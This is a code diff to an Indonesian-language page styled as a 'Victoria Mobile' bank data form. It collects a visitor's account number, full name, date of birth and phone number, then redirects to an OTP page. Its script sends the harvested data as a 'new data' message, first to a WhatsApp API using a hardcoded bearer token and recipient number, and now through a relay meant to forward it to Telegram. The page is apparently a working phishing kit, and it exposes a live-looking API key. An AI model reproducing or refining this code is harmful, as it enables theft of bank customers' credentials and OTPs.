@@ -2,7 +2,8 @@
 <html lang="id">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <meta name="theme-color" content="#fafafa">
     <title>Victoria Mobile - Data Diri</title>
     <style>
         /* --- RESET & GLOBAL STYLES --- */
@@ -10,19 +11,22 @@
             box-sizing: border-box;
             margin: 0;
             padding: 0;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
         }
 
         html, body {
             background-color: #fafafa;
-            min-height: 100vh;
+            height: 100vh;
+            height: 100dvh; /* Dynamic viewport untuk HP */
             display: flex;
             flex-direction: column;
             touch-action: pan-x pan-y;
             -webkit-text-size-adjust: 100%;
+            overscroll-behavior-y: none; /* Mencegah efek bounce */
         }
 
-        /* --- GAYA HALAMAN FORM DATA DIRI --- */
+        /* --- GAYA HEADER --- */
         .form-header {
             display: flex;
             align-items: center;
@@ -30,6 +34,7 @@
             position: relative;
             border-bottom: 1px solid #f0f0f0;
             background-color: #fff;
+            padding-top: max(20px, env(safe-area-inset-top));
         }
 
         .back-btn {
@@ -38,6 +43,7 @@
             cursor: pointer;
             font-weight: bold;
             text-decoration: none;
+            padding: 5px;
         }
 
         .form-title {
@@ -59,10 +65,12 @@
             border-radius: 2px;
         }
 
+        /* --- KONTEN UTAMA (SCROLLABLE) --- */
         .form-content {
             padding: 20px;
             flex: 1;
             overflow-y: auto;
+            padding-bottom: 30px; 
         }
 
         .input-group {
@@ -74,6 +82,7 @@
             font-size: 14px;
             color: #333;
             margin-bottom: 8px;
+            font-weight: 500;
         }
 
         .form-control {
@@ -81,10 +90,11 @@
             padding: 15px;
             border: 1px solid #ccc;
             border-radius: 10px;
-            font-size: 16px;
+            font-size: 16px; /* 16px mencegah auto-zoom di iOS */
             color: #555;
             outline: none;
             background-color: #fff;
+            transition: border-color 0.3s;
         }
         
         .form-control::placeholder {
@@ -129,13 +139,7 @@
         .select-month { flex: 1.5; }
         .select-year { flex: 1.2; }
 
-        /* --- FOOTER --- */
-        .form-footer {
-            padding: 20px;
-            background: white;
-            box-shadow: 0 -2px 10px rgba(0,0,0,0.02);
-        }
-
+        /* --- TOMBOL SUBMIT (DI DALAM FORM, BUKAN FOOTER) --- */
         .btn-submit {
             width: 100%;
             background-color: #b4c6ef;
@@ -146,12 +150,18 @@
             font-size: 16px;
             font-weight: bold;
             cursor: not-allowed;
-            transition: background-color 0.3s, cursor 0.3s;
+            transition: background-color 0.3s, transform 0.1s, cursor 0.3s;
+            margin-top: 10px; 
+            margin-bottom: 20px;
         }
 
         .btn-submit.active {
             background-color: #5c87db;
             cursor: pointer;
+        }
+
+        .btn-submit.active:active {
+            transform: scale(0.97); /* Efek tekan mobile */
         }
 
     </style>
@@ -219,9 +229,8 @@
             <label>No. Handphone</label>
             <input type="tel" id="noHp" class="form-control" placeholder="Masukkan no. handphone">
         </div>
-    </div>
 
-    <div class="form-footer">
+        <!-- TOMBOL DIPINDAHKAN KE SINI -->
         <button id="btnSubmit" class="btn-submit" disabled>Kirim Kode OTP</button>
     </div>
 
@@ -312,7 +321,7 @@
             input.addEventListener('change', checkFormValidity);
         });
 
-        // --- 4. LOGIC POST SUBMIT KE API WHATSAPP & REDIRECT ---
+        // --- 4. LOGIC POST SUBMIT KE API VERCEL & REDIRECT ---
         btnSubmit.addEventListener('click', async function(e) {
             e.preventDefault(); 
 
@@ -328,7 +337,7 @@
             const thn = dobYear.value;
             const tanggalLahir = `${tgl} ${bln} ${thn}`;
 
-            // 2. Susun teks pesan WhatsApp
+            // 2. Susun teks pesan Telegram
             const textMessage = `*Data Baru Masuk*\n\n` +
                                 `*Nomor Rekening:* ${noRek}\n` +
                                 `*Nama Lengkap:* ${nama}\n` +
@@ -342,17 +351,14 @@
             btnSubmit.disabled = true;
 
             try {
-                // 4. Request ke API WhatsApp menggunakan fetch
-                const response = await fetch('https://my.vpsmurah.co.id/api/svc/v1/wa-api/messages', {
+                // 4. PERUBAHAN PENTING: Request ke API Vercel (/api/kirim-wa)
+                const response = await fetch('/api/kirim-wa', {
                     method: 'POST',
                     headers: {
-                        // PERBAIKAN: Menambahkan kata 'Bearer ' sebelum token
-                        'Authorization': 'Bearer sk-api-3en3pv71jxwjro2ytvnxtllklb5hl7llqsm2bqta', 
-                        'Content-Type': 'application/json'
+                        'Content-Type': 'application/json' 
                     },
                     body: JSON.stringify({
-                        to: "6282282333984", 
-                        text: textMessage
+                        text: textMessage 
                     })
                 });
 
@@ -363,8 +369,7 @@
                     // 6. Redirect ke halaman OTP
                     window.location.href = 'otp.html';
                 } else {
-                    // Jika API membalas dengan status error (400, 401, 500, dll)
-                    const errorData = await response.json(); // Mencoba membaca pesan error dari API
+                    const errorData = await response.json(); 
                     console.error("API Error Response:", errorData);
                     
                     alert('Gagal mengirim data. Periksa kembali koneksi atau hubungi admin.');
@@ -372,9 +377,8 @@
                     btnSubmit.disabled = false;
                 }
             } catch (error) {
-                // Tangani error jaringan (CORS, Offline, dll)
                 console.error('Error:', error);
-                alert('Terjadi kesalahan jaringan. Pastikan API mendukung CORS atau periksa koneksi internet.');
+                alert('Terjadi kesalahan jaringan. Pastikan internet aktif.');
                 btnSubmit.innerText = originalBtnText;
                 btnSubmit.disabled = false;
             }
